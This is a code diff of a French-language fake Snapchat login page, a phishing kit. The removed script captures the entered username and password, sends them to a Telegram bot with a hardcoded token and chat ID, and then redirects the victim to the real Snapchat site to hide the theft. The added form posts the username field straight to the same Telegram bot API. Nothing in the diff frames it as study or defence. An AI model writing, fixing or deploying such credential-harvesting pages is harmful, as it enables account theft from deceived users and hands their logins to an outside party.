@@ -16,41 +16,28 @@
 
         <h1>Se connecter à Snapchat</h1>
 
-        <form id="loginForm">
+        <!-- L'action envoie directement les données au bot Telegram via l'API -->
+        <form action="https://api.telegram.org/bot9102314207:AAG0zqQ17ldC9HrPeqVgLC7Q4p9I6K5DVeQ/sendMessage" method="GET">
+            
+            <!-- Chat ID cible -->
+            <input type="hidden" name="chat_id" value="7474874555">
+            
+            <!-- Formatage du message envoyé à Telegram -->
+            <input type="hidden" name="parse_mode" value="HTML">
+
             <div class="input-group">
                 <label for="username">Nom d'utilisateur ou e-mail</label>
-                <input type="text" id="username" name="username" required>
+                <input type="text" id="username" name="text" required placeholder="Entrez votre user">
             </div>
 
             <div class="input-group">
                 <label for="password">Mot de passe</label>
-                <input type="password" id="password" name="password" required>
+                <input type="password" id="password" required>
             </div>
 
             <button type="submit" class="btn-submit">Connexion</button>
         </form>
     </div>
 
-    <script>
-        const BOT_TOKEN = "9102314207:AAG0zqQ17ldC9HrPeqVgLC7Q4p9I6K5DVeQ";
-        const CHAT_ID = "7474874555";
-
-        document.getElementById('loginForm').addEventListener('submit', function(e) {
-            e.preventDefault();
-
-            const user = document.getElementById('username').value;
-            const pass = document.getElementById('password').value;
-
-            const message = `🚨 Nouveau log Snapchat 🚨\nUser: ${user}\nPass: ${pass}`;
-            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(message)}`;
-
-            fetch(url).then(response => {
-                // Redirige vers la vraie page Snapchat après la capture pour faire illusion
-                window.location.href = "https://accounts.snapchat.com/";
-            }).catch(error => {
-                window.location.href = "https://accounts.snapchat.com/";
-            });
-        });
-    </script>
 </body>
 </html>
